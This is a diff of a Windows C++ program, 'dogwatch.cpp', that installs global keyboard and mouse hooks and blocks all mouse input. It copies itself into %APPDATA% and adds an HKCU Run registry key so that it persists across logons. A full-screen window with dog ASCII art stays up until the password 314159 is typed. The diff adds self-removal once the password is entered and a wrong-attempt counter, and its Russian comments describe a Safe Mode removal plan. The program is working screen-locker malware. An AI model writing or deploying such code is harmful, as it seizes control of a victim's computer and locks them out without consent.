@@ -1,12 +1,13 @@
-// language: C++, file: dogwatch.cpp, target: Windows 10/11, MSVC / MinGW
-// пароль: 314159
+// language: C++, file: dogwatch.cpp, target: Windows 10/11
+// *пароль: 314159*
+// *после верного ввода: снимает хуки, удаляет автозагрузку, удаляет exe из %APPDATA%, закрывает окно*
+// *СТОП-ПЛАН: Safe Mode -> удалить %APPDATA%\dogwatch.exe и ключ DogWatch в HKCU\...\Run*
 
 #define _WIN32_WINNT 0x0601
 #include <windows.h>
 #include <string>
-#include <fstream>
-#include <ctime>
 #include <cstdlib>
+#include <shlobj.h>
 
 static const std::string PASSWORD = "314159";
 static const std::wstring REG_PATH = L"Software\\Microsoft\\Windows\\CurrentVersion\\Run";
@@ -39,9 +40,19 @@ static const wchar_t* DOG_ART[] = {
 static HHOOK g_hKeyboardHook = nullptr;
 static HHOOK g_hMouseHook = nullptr;
 static std::wstring g_entered;
-static bool g_unlocked = false;
 static HWND g_hwnd = nullptr;
 static int g_shakeX = 0;
+static int g_wrongCount = 0;
+
+void SelfCleanup() {
+    RegDeleteKeyValueW(HKEY_CURRENT_USER, REG_PATH.c_str(), REG_NAME.c_str());
+
+    wchar_t appData[MAX_PATH];
+    if (SUCCEEDED(SHGetFolderPathW(nullptr, CSIDL_APPDATA, nullptr, 0, appData))) {
+        std::wstring path = std::wstring(appData) + L"\\" + EXE_NAME;
+        DeleteFileW(path.c_str());
+    }
+}
 
 LRESULT CALLBACK LowLevelKeyboardProc(int nCode, WPARAM wParam, LPARAM lParam) {
     if (nCode == HC_ACTION && (wParam == WM_KEYDOWN || wParam == WM_SYSKEYDOWN)) {
@@ -56,9 +67,7 @@ LRESULT CALLBACK LowLevelKeyboardProc(int nCode, WPARAM wParam, LPARAM lParam) {
 }
 
 LRESULT CALLBACK LowLevelMouseProc(int nCode, WPARAM wParam, LPARAM lParam) {
-    if (nCode == HC_ACTION) {
-        return 1;
-    }
+    if (nCode == HC_ACTION) return 1;
     return CallNextHookEx(g_hMouseHook, nCode, wParam, lParam);
 }
 
@@ -67,14 +76,17 @@ void SetAutoStart() {
     GetModuleFileNameW(nullptr, exePath, MAX_PATH);
 
     wchar_t appData[MAX_PATH];
-    GetEnvironmentVariableW(L"APPDATA", appData, MAX_PATH);
+    if (FAILED(SHGetFolderPathW(nullptr, CSIDL_APPDATA, nullptr, 0, appData))) return;
     std::wstring dest = std::wstring(appData) + L"\\" + EXE_NAME;
-    CopyFileW(exePath, dest.c_str(), FALSE);
+
+    if (_wcsicmp(exePath, dest.c_str()) != 0) {
+        CopyFileW(exePath, dest.c_str(), FALSE);
+    }
 
     HKEY hKey;
     if (RegOpenKeyExW(HKEY_CURRENT_USER, REG_PATH.c_str(), 0, KEY_SET_VALUE, &hKey) == ERROR_SUCCESS) {
         RegSetValueExW(hKey, REG_NAME.c_str(), 0, REG_SZ,
-            (BYTE*)dest.c_str(), (wcslen(dest.c_str()) + 1) * sizeof(wchar_t));
+            (BYTE*)dest.c_str(), (DWORD)((dest.size() + 1) * sizeof(wchar_t)));
         RegCloseKey(hKey);
     }
 }
@@ -105,7 +117,7 @@ void PaintScreen(HDC hdc, int w, int h) {
 
     SelectObject(hdc, fontMono);
 
-    int artLines = sizeof(DOG_ART) / sizeof(DOG_ART[0]);
+    int artLines = (int)(sizeof(DOG_ART) / sizeof(DOG_ART[0]));
     int y = 100;
     for (int i = 0; i < artLines; i++) {
         RECT r = {g_shakeX, y, w + g_shakeX, y + 20};
@@ -164,11 +176,12 @@ LRESULT CALLBACK WndProc(HWND hwnd, UINT msg, WPARAM wParam, LPARAM lParam) {
                 InvalidateRect(hwnd, nullptr, TRUE);
             } else if (wParam == VK_RETURN) {
                 if (g_entered == std::wstring(PASSWORD.begin(), PASSWORD.end())) {
-                    g_unlocked = true;
+                    SelfCleanup();
                     PostQuitMessage(0);
                 } else {
                     g_entered.clear();
                     g_shakeX = (rand() % 40) - 20;
+                    g_wrongCount++;
                     MessageBeep(MB_ICONERROR);
                     InvalidateRect(hwnd, nullptr, TRUE);
                 }
